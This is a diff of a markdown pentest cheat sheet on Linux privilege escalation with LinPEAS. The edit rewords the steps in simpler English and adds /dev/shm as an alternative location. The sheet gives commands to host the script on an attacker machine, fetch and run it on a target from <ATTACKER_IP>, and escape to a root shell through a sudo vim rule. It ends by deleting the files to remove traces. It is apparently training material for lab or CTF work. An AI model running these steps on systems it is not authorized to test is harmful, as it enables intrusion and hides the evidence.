@@ -1,12 +1,12 @@
 # Linux Privilege Escalation Enumeration: LinPEAS
 
-* **What is LinPEAS?** `linpeas.sh` (Linux Privilege Escalation Awesome Script) is an automated enumeration tool. It does not exploit the system itself; instead, it scans the Linux target and highlights potential privilege escalation paths in **Red/Yellow**.
-* **When to use (Use Case):** Run `linpeas.sh` immediately after getting a low-privileged user shell (`lucky`, `www-data`, etc.) to find misconfigured `sudo` rules, SUID binaries, cron jobs, capabilities, or credentials.
+* **What is LinPEAS?** `linpeas.sh` is an automatic scanning script. It does not hack the system by itself; it checks the Linux machine and highlights weak spots (like bad `sudo` rules, SUID files, cron jobs, or saved passwords) in **Red/Yellow**.
+* **When to use:** Run `linpeas.sh` right after getting a normal user shell (`lucky`, `www-data`, etc.) to find a way to become `root`.
 
 ---
 
-### Step 1: Host LinPEAS on Attacker Machine (Kali)
-* **Use Case:** Start a temporary Python HTTP server in the directory containing `linpeas.sh` so the target machine can download it. *(Note: `-d` requires a folder path, not a file path).*
+### Step 1: Start a Web Server on Your Kali Machine
+* **Why:** Start a simple Python server in the folder where `linpeas.sh` is saved so the target machine can download it. *(Note: `-d` needs a folder path, not a file name).*
 
 ```bash
 python3 -m http.server 8000 -d /usr/share/peass/linpeas
@@ -14,55 +14,65 @@ python3 -m http.server 8000 -d /usr/share/peass/linpeas
 
 ---
 
-### Step 2: Transfer and Run LinPEAS on Target Machine
+### Step 2: Download and Run LinPEAS on the Target Machine
 
-* **Download `linpeas.sh` into a writable directory (`/tmp`):**
+> **Note — `/tmp` vs `/dev/shm` & Path Rule:**
+> * **`/tmp` (First Choice):** Every user can write and run files here. Use this folder first.
+> * **`/dev/shm` (RAM Folder):** Files here stay in **RAM** instead of the hard disk, so it is faster and cleaner. Use `/dev/shm` if `/tmp` blocks running scripts (`noexec`).
+> * **Path Rule:** Do **not** add `./` before `/tmp/linpeas.sh` because `/tmp/linpeas.sh` is already a full path. Only use `./linpeas.sh` if you first run `cd /tmp` or `cd /dev/shm`.
+
+* **Download `linpeas.sh` into `/tmp`:**
 ```bash
 wget http://<ATTACKER_IP>:8000/linpeas.sh -O /tmp/linpeas.sh
 ```
 
-* **Give execute permission to the script:**
+* *(Alternative)* **Download `linpeas.sh` into `/dev/shm` (RAM):**
+```bash
+wget http://<ATTACKER_IP>:8000/linpeas.sh -O /dev/shm/linpeas.sh
+```
+
+* **Give run permission to the file:**
 ```bash
 chmod +x /tmp/linpeas.sh
 ```
 
-* **Run the LinPEAS scan:**
+* **Run the LinPEAS scan (Full path — no `./` needed):**
 ```bash
 /tmp/linpeas.sh
 ```
 
-* *(Optional) Run LinPEAS and save the output to a file for later reading:*
+* *(Optional)* **Run LinPEAS and save the result in a text file:**
 ```bash
 /tmp/linpeas.sh | tee /tmp/linpeas_out.txt
 ```
 
 ---
 
-### Step 3: Analyze the Output (Signal vs. Noise)
-* **Red Text + Yellow Background (High-confidence vector):** Highest priority findings (e.g., `(ALL : ALL) NOPASSWD: /usr/bin/vim`). Check these first.
-* **Red Text:** Strong probability vectors (unusual SUID binaries, writable scripts, or exposed passwords/SSH keys).
-* **Filtering False Positives:** Not every Red/Yellow line leads to a direct root shell. Ignore standard system defaults (like `/usr/bin/dumpcap` with `cap_net_raw`) and focus on custom misconfigurations (`sudo` rules, custom SUID binaries, or `cap_setuid`).
+### Step 3: Read the Output (Real Bugs vs. Normal Files)
+* **Red Text + Yellow Background:** Most important findings (for example: `(ALL : ALL) NOPASSWD: /usr/bin/vim`). Check these first.
+* **Red Text:** Strong hints (unusual SUID files, editable root scripts, or saved passwords/SSH keys).
+* **Skip False Alarms:** Every Red/Yellow line does not give `root`. Ignore default Linux tools (like `/usr/bin/dumpcap` with `cap_net_raw`) and focus on custom rules (`sudo` permissions, custom SUID files, or `cap_setuid`).
 
 ---
 
-### Step 4: Exploit Using GTFOBins & Clean Up
+### Step 4: Get Root with GTFOBins & Clean Up
 
-* **Check `sudo` privileges manually (verification):**
+* **Check `sudo` permissions manually:**
 ```bash
 sudo -l
 ```
 
-* **Exploit the binary using GTFOBins (`Sudo` method example for `vim`):**
+* **Run the GTFOBins command to get a `root` shell (`vim` example):**
 ```bash
 sudo /usr/bin/vim -c ':!/bin/bash'
 ```
 
-* **Verify root access:**
+* **Check if you are `root`:**
 ```bash
 id
 ```
 
-* **Cleanup (After Getting Root):** Remove temporary enumeration files from `/tmp` so no traces are left behind:
+* **Clean up (Delete temporary files after getting `root`):**
 ```bash
-rm -f /tmp/linpeas.sh
+rm -f /tmp/linpeas.sh /dev/shm/linpeas.sh
 ```
